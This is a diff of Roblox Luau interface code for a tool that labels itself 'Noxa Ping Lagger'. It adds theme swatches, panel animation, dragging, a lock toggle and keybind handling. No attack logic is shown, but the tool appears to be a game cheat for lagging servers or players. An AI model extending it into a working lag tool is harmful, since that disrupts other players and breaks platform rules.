+local CustomizeStroke = new("UIStroke", { Color = color, Thickness = 1.3, Transparency = 0.35, Parent = Customize })
+local CustomizeScale  = new("UIScale", { Scale = 0.66, Parent = Customize })
+
+new("TextLabel", {
+    Position = UDim2.new(0, 12, 0, 8),
+    Size = UDim2.new(1, -40, 0, 18),
+    BackgroundTransparency = 1,
+    Text = "Customize",
+    TextColor3 = color8,
+    TextSize = 14,
+    Font = Enum.Font.GothamBlack,
+    ZIndex = 61,
+    Parent = Customize,
+})
+
+local CloseCustomize = new("TextButton", {
+    Position = UDim2.new(1, -30, 0, 6),
+    Size = UDim2.new(0, 24, 0, 24),
+    BackgroundColor3 = Color3.fromRGB(14, 22, 34),
+    Text = "×",
+    TextColor3 = color7,
+    TextSize = 14,
+    Font = Enum.Font.GothamBold,
+    AutoButtonColor = false,
+    ZIndex = 61,
+    Parent = Customize,
+})
+round(CloseCustomize, 999)
+
+local Divider = new("Frame", {
+    Position = UDim2.new(0, 10, 0, 32),
+    Size = UDim2.new(1, -20, 0, 1),
+    BackgroundColor3 = color,
+    BorderSizePixel = 0,
+    ZIndex = 61,
+    Parent = Customize,
+})
+round(Divider, 999)
+
+local ThemeScroll = new("ScrollingFrame", {
+    Position = UDim2.new(0, 8, 0, 38),
+    Size = UDim2.new(1, -16, 1, -46),
+    BackgroundTransparency = 1,
+    BorderSizePixel = 0,
+    ScrollBarThickness = 2,
+    ScrollBarImageColor3 = color,
+    CanvasSize = UDim2.new(0, 0, 0, 0),
+    AutomaticCanvasSize = Enum.AutomaticSize.Y,
+    ZIndex = 61,
+    Parent = Customize,
+})
+round(ThemeScroll, 8)
+new("UIListLayout", { Padding = UDim.new(0, 7), SortOrder = Enum.SortOrder.LayoutOrder, Parent = ThemeScroll })
+new("UIPadding", { PaddingTop = UDim.new(0, 6), PaddingBottom = UDim.new(0, 8), Parent = ThemeScroll })
+
+new("TextLabel", {
+    Size = UDim2.new(1, 0, 0, 14),
+    BackgroundTransparency = 1,
+    Text = "NOXA THEME",
+    TextColor3 = Color3.fromRGB(140, 160, 190),
+    TextSize = 9,
+    Font = Enum.Font.GothamBlack,
+    TextXAlignment = Enum.TextXAlignment.Left,
+    ZIndex = 61,
+    Parent = ThemeScroll,
+})
+
+local ThemeGrid = new("Frame", {
+    Size = UDim2.new(1, 0, 0, 90),
+    BackgroundTransparency = 1,
+    ZIndex = 61,
+    Parent = ThemeScroll,
+})
+new("UIGridLayout", {
+    CellSize = UDim2.new(0, 48, 0, 36),
+    CellPadding = UDim2.new(0, 4, 0, 4),
+    SortOrder = Enum.SortOrder.LayoutOrder,
+    Parent = ThemeGrid,
+})
+
+-- ------------------------------------------------------------
+-- THEME SWATCHES
+-- ------------------------------------------------------------
+local themeStrokeByBtn = {}
+local selectedStroke  = nil
+
+local function applyThemeEverywhere(t)
+    applyTheme(t)
+
+    pcall(function()
+        InnerStroke.Color        = color
+        CustomizeStroke.Color    = color
+        FloatStroke.Color        = color
+        Title.TextColor3         = color
+        FloatTitle.TextColor3    = color
+        ActivateStroke.Color     = color
+        PowerBoxStroke.Color     = color
+        LockStroke.Color         = color
+        MinStroke.Color          = color
+        AccentBar.BackgroundColor3 = color
+        Divider.BackgroundColor3 = color
+        CounterStroke.Color      = color
+        CounterGlowStroke.Color  = color
+        FloatActivate.BackgroundColor3 = config.active and Color3.fromRGB(200,0,0) or color5
+        FloatActivate.TextColor3 = config.active and color8 or color
+        AutoBtn.BackgroundColor3 = config.autoBrain and color or color5
+        AutoBtn.TextColor3 = config.autoBrain and Color3.fromRGB(8,20,30) or color6
+    end)
+
+    for _, s in pairs(themeStrokeByBtn) do
+        s.Color = Color3.fromRGB(55, 55, 65)
+        s.Transparency = 0.35
+    end
+
+    refreshActivateUI()
+    if refreshFloat then refreshFloat() end
+    saveConfig()
+end
+
+for i, t in ipairs(themes) do
+    local btn = new("TextButton", {
+        LayoutOrder = i,
+        BackgroundColor3 = t.ad,
+        BorderSizePixel = 0,
+        Text = "",
+        AutoButtonColor = false,
+        ZIndex = 63,
+        Parent = ThemeGrid,
+    })
+    round(btn, 10)
+    new("UIGradient", {
+        Rotation = 90,
+        Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0,   t.ad),
+            ColorSequenceKeypoint.new(0.5, t.accent),
+            ColorSequenceKeypoint.new(1,   t.a2),
+        }),
+        Parent = btn,
+    })
+    local s = new("UIStroke", { Color = Color3.fromRGB(55, 55, 65), Thickness = 1, Transparency = 0.35, Parent = btn })
+    themeStrokeByBtn[btn] = s
+
+    new("TextLabel", {
+        AnchorPoint = Vector2.new(0.5, 1),
+        Position = UDim2.new(0.5, 0, 1, -2),
+        Size = UDim2.new(1, -10, 0, 10),
+        BackgroundTransparency = 1,
+        Text = t.name:upper(),
+        TextColor3 = Color3.fromRGB(12, 12, 14),
+        TextSize = 7,
+        Font = Enum.Font.GothamBlack,
+        ZIndex = 64,
+        Parent = btn,
+    })
+
+    if t.name == config.themeName then
+        selectedStroke = s
+        applyThemeEverywhere(t)
+        s.Color = color
+        s.Transparency = 0
+    end
+
+    btn.MouseButton1Click:Connect(function()
+        if selectedStroke then
+            tween(selectedStroke, TI_FAST, { Color = Color3.fromRGB(55, 55, 65), Transparency = 0.35 })
+        end
+        selectedStroke = s
+        applyThemeEverywhere(t)
+        tween(s, TI_FAST, { Color = color, Transparency = 0 })
+    end)
+end
+
+-- ------------------------------------------------------------
+-- CUSTOMIZE OPEN/CLOSE
+-- ------------------------------------------------------------
+local customizeOpen = false
+
+local function openCustomize()
+    if customizeOpen then return end
+    customizeOpen = true
+    Customize.Visible = true
+    Customize.Position = UDim2.new(Customize.Position.X.Scale, Customize.Position.X.Offset - 18, Customize.Position.Y.Scale, Customize.Position.Y.Offset + 12)
+    CustomizeScale.Scale = config.customizeScale * 0.85
+    tween(CustomizeScale, TI_BACK, { Scale = config.customizeScale })
+    tween(Customize, TI_BACK, { Position = UDim2.new(0.5, 170, 0.5, 0) })
+end
+
+local function closeCustomizePanel()
+    if not customizeOpen then return end
+    customizeOpen = false
+    tween(CustomizeScale, TweenInfo.new(0.24, Enum.EasingStyle.Quint, Enum.EasingDirection.In), { Scale = config.customizeScale * 0.8 })
+    tween(Customize, TweenInfo.new(0.24, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+        Position = UDim2.new(0.5, 170 + 12, 0.5, 20),
+    })
+    task.delay(0.26, function()
+        if not customizeOpen then
+            Customize.Visible = false
+            Customize.Position = UDim2.new(0.5, 170, 0.5, 0)
+        end
+    end)
+end
+
+CloseCustomize.MouseButton1Click:Connect(closeCustomizePanel)
+
+-- ============================================================
+-- MINIMIZE / RESTORE
+-- ============================================================
+local function minimizePhone()
+    Phone.Visible = false
+    Float.Visible = true
+    FloatScale.Scale = config.phoneScale
+    refreshFloat()
+end
+local function restorePhone()
+    Phone.Visible = true
+    Float.Visible = false
+end
+
+MinBtn.MouseButton1Click:Connect(minimizePhone)
+OpenBtn.MouseButton1Click:Connect(restorePhone)
+
+-- ============================================================
+-- DRAGGING (lock-aware, no rogue UIScale on big frames)
+-- ============================================================
+local function makeDraggable(frame, onMoved)
+    local dragging, dragStart, startPos
+
+    frame.InputBegan:Connect(function(input)
+        if config.locked then
+            -- tiny nudge feedback, never scale the frame
+            local orig = frame.Position
+            frame.Position = UDim2.new(orig.X.Scale, orig.X.Offset + 3, orig.Y.Scale, orig.Y.Offset)
+            task.delay(0.05, function()
+                if frame and frame.Parent then frame.Position = orig end
+            end)
+            return
+        end
+        if input.UserInputType == Enum.UserInputType.MouseButton1
+           or input.UserInputType == Enum.UserInputType.Touch then
+            dragging  = true
+            dragStart = input.Position
+            startPos  = frame.Position
+        end
+    end)
+
+    UserInputService.InputChanged:Connect(function(input)
+        if not dragging then return end
+        if config.locked then dragging = false; return end
+        if input.UserInputType ~= Enum.UserInputType.MouseMovement
+           and input.UserInputType ~= Enum.UserInputType.Touch then return end
+        local delta = input.Position - dragStart
+        frame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X,
+                                   startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    end)
+
+    UserInputService.InputEnded:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1
+           or input.UserInputType == Enum.UserInputType.Touch then
+            if dragging and onMoved then onMoved(frame.Position) end
+            dragging = false
+        end
+    end)
+end
+
+makeDraggable(Phone, function(pos)
+    config.posSX = pos.X.Scale
+    config.posOX = pos.X.Offset
+    config.posSY = pos.Y.Scale
+    config.posOY = pos.Y.Offset
+    saveConfig()
+end)
+makeDraggable(Header)
+makeDraggable(Float)
+
+-- ============================================================
+-- LOCK BUTTON (fixed animation + never hides neighbors)
+-- ============================================================
+local lockPulseToken = 0
+
+local function refreshLock(animate)
+    lockPulseToken += 1
+    local myToken = lockPulseToken
+
+    if config.locked then
+        LockBtn.Text             = "🔒"
+        LockBtn.TextColor3       = color8
+        LockBtn.BackgroundColor3 = Color3.fromRGB(60, 20, 80)
+        LockStroke.Color         = color
+        LockStroke.Transparency  = 0.15
+    else
+        LockBtn.Text             = "🔓"
+        LockBtn.TextColor3       = color6
+        LockBtn.BackgroundColor3 = color5
+        LockStroke.Color         = color
+        LockStroke.Transparency  = 0.55
+    end
+
+    -- Re-assert ZIndex every time so nothing overlaps the header buttons
+    LockBtn.ZIndex    = 8
+    MinBtn.ZIndex     = 8
+    LockStroke.ZIndex = 9
+    MinStroke.ZIndex  = 9
+
+    if animate and myToken == lockPulseToken then
+        popAndShake(LockBtn, 1.18, 2.5, 0.22)
+        local oldT, oldTr = LockStroke.Thickness, LockStroke.Transparency
+        LockStroke.Thickness    = oldT + 2
+        LockStroke.Transparency = 0.05
+        tween(LockStroke, TI_FAST, { Thickness = oldT, Transparency = oldTr })
+    end
+end
+
+LockBtn.MouseButton1Click:Connect(function()
+    config.locked = not config.locked
+    refreshLock(true)
+    saveConfig()
+end)
+refreshLock(false)
+
+-- ============================================================
+-- KEYBIND
+-- ============================================================
+local capturingKey = false
+KeybindBtn.MouseButton1Click:Connect(function()
+    capturingKey = true
+    KeybindBtn.Text = "[...]"
+    KeybindBtn.TextColor3 = color
+end)
+
+UserInputService.InputBegan:Connect(function(input, processed)
+    if processed then return end
+    if capturingKey then
+        if input.UserInputType == Enum.UserInputType.Keyboard and input.KeyCode ~= Enum.KeyCode.Unknown then
+            config.keybind = input.KeyCode
+            capturingKey = false
+            KeybindBtn.Text = "[" .. config.keybind.Name .. "]"
+            KeybindBtn.TextColor3 = color7
+            saveConfig()
+        end
+        return
+    end
+    if input.KeyCode == config.keybind then
+        onToggle()
+        refreshFloat()
+    end
+end)
+
+-- ============================================================
+-- INIT
+-- ============================================================
+Phone.Size = UDim2.new(0, 260, 0, 300)
+tween(Phone, TI_BACK, { Size = UDim2.new(0, 300, 0, 360) })
+
+PowerLabel.Text = fmtPower(config.power)
+PowerBox.Text   = tostring(config.power)
+refreshActivateUI()
+refreshFloat()
+
+print("[Noxa] Ping Lagger ready (Bubble core + Noxa UI)")
